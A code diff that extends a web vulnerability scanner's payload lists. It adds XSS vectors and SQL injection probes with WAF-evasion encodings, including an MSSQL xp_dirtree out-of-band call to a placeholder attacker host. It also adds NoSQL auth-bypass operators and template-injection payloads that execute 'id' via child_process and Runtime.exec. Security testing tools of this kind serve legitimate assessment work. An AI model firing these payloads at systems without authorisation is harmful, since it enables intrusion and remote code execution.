@@ -143,10 +143,29 @@ XSS_PAYLOADS += [
     '<video><source onerror=alert(1)>',
 ]
 
+# Modern contexts and mutation-XSS candidates. These are prepended so the
+# bounded scan still exercises them on targets where the classic list is long.
+XSS_MODERN_PAYLOADS = [
+    '<input autofocus onfocus=alert(1)>',
+    '<select autofocus onfocus=alert(1)>',
+    '<textarea autofocus onfocus=alert(1)>',
+    '<video><source onerror=alert(1)>',
+    '<audio><source onerror=alert(1)>',
+    '<svg><animate onbegin=alert(1) attributeName=x dur=1s>',
+    '<math><mtext><table><mglyph><style><img src=x onerror=alert(1)>',
+    '<noscript><p title="</noscript><img src=x onerror=alert(1)>">',
+    '<iframe srcdoc="&lt;script&gt;alert(1)&lt;/script&gt;">',
+    '<object data="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">',
+    '<a href="java\tscript:alert(1)">x</a>',
+    '{{constructor.constructor(\'alert(1)\')()}}',
+    '{{$eval.constructor(\'alert(1)\')()}}',
+]
+XSS_PAYLOADS = XSS_MODERN_PAYLOADS + XSS_PAYLOADS
+
 def test_xss(url: str, session: requests.Session, params: List[Dict]):
     """Test for reflected XSS in all discovered parameters."""
     for param in params:
-        for payload in XSS_PAYLOADS[:12]:  # limit to first 8 for speed
+        for payload in XSS_PAYLOADS[:28]:  # bounded: modern + classic
             try:
                 if param["type"] == "get":
                     test_url = _with_param(url, param["name"], payload)
@@ -209,6 +228,13 @@ SQLI_ERROR_PATTERNS = [
     r"Unclosed quotation mark",
     r"Incorrect syntax near",
     r"syntax error.*at or near",
+    r"quoted string not properly terminated",
+    r"unterminated quoted string",
+    r"SQLSTATE\[",
+    r"MongoError",
+    r"E11000 duplicate key",
+    r"Cast to ObjectId failed",
+    r"json parse error",
 ]
 
 SQLI_PAYLOADS = [
@@ -313,10 +339,34 @@ SQLI_PAYLOADS += [
     ('" OR 1=1--', "double_or_true"),
     ("') OR 1=1--", "paren_or_true"),
     ("'||(SELECT 1)||'", "concat_probe"),
+    # DB-specific error/time/union probes.
+    ("' AND 1=dbms_pipe.receive_message(('a'),3)--", "oracle_pipe_sleep"),
+    ("' AND 1=randomblob(1000000)--", "sqlite_randomblob"),
+    ("' AND 1=(SELECT count(*) FROM generate_series(1,3))--", "pg_series"),
+    ("' AND GTID_SUBSET(CONCAT(0x7e,version()),0)--", "mysql_gtid"),
+    ("' AND JSON_KEYS((SELECT CONVERT((SELECT version()) USING utf8)))--", "mysql_json"),
+    ("' PROCEDURE ANALYSE(EXTRACTVALUE(1,CONCAT(0x7e,version())),1)--", "mysql_analyse"),
+    ("'; EXEC master..xp_dirtree '\\\\attacker.invalid\\share'--", "mssql_dirtree_oob"),
+    # WAF/parser encodings.
+    ("'/*!50000OR*/1=1--", "waf_mysql_version_comment"),
+    ("'%0aOR%0a1=1--", "waf_newline_or"),
+    ("'%09OR%091=1--", "waf_tab_or"),
+    ("' UNION%0aSELECT NULL--", "waf_union_newline"),
+    ("'%55NION%20SELECT NULL--", "waf_union_encoded"),
+    ("' oR/**/1=1--", "waf_case_comment"),
+    # NoSQL operators.
+    ('{"$where":"sleep(3000)"}', "nosql_where_sleep"),
+    ('{"$regex":".*"}', "nosql_regex"),
+    ('{"$expr":{"$eq":[1,1]}}', "nosql_expr"),
+    ('{"$function":{"body":"return 1"}}', "nosql_function"),
+    ('{"$or":[{},{"a":1}]}', "nosql_or"),
+    ('{"username":{"$ne":""}}', "nosql_auth_bypass"),
 ]
 
 SQLI_HEADERS = ["X-Forwarded-For", "X-Real-IP", "User-Agent", "Referer",
-                "X-Forwarded-Host"]
+                "X-Forwarded-Host", "CF-Connecting-IP", "True-Client-IP",
+                "X-Client-IP", "X-Remote-IP", "X-Originating-IP",
+                "X-Forwarded-Prefix"]
 
 
 def test_sqli_entrypoints(url: str, session: requests.Session):
@@ -575,6 +625,21 @@ SSTI_RCE = {
     "Mako": [
         "${__import__('os').popen('id').read()}",
     ],
+    "Smarty": [
+        "{system('id')}",
+    ],
+    "EJS": [
+        "<%= global.process.mainModule.require('child_process').execSync('id') %>",
+    ],
+    "Thymeleaf": [
+        "__${T(java.lang.Runtime).getRuntime().exec('id')}__::.x",
+    ],
+    "Spring": [
+        "${T(java.lang.Runtime).getRuntime().exec('id')}",
+    ],
+    "Velocity": [
+        "#set($x=$class.inspect('java.lang.Runtime'))",
+    ],
 }
 
 SSTI_DETECTION += [
@@ -590,6 +655,14 @@ SSTI_DETECTION += [
     ("[[7*7]]", "49", "Generic"),
     ("{{7*'7'}}", "7777777", "Jinja2"),
     ("${7*7}", "49", "JSP/EL"),
+    # Engine-specific arithmetic probes.
+    ("*{7331*7}", "51317", "Thymeleaf"),
+    ("[[${7331*7}]]", "51317", "Thymeleaf"),
+    ("__${7331*7}__::.x", "51317", "Thymeleaf/Spring"),
+    ("#set($x=7331*7)$x", "51317", "Velocity"),
+    ("@(7331*7)", "51317", "Razor"),
+    ("${7331*7}", "51317", "JSP/EL"),
+    ("<%= 7331*7 %>", "51317", "EJS/ERB"),
 ]
 
 def test_ssti(url: str, session: requests.Session, params: List[Dict]):
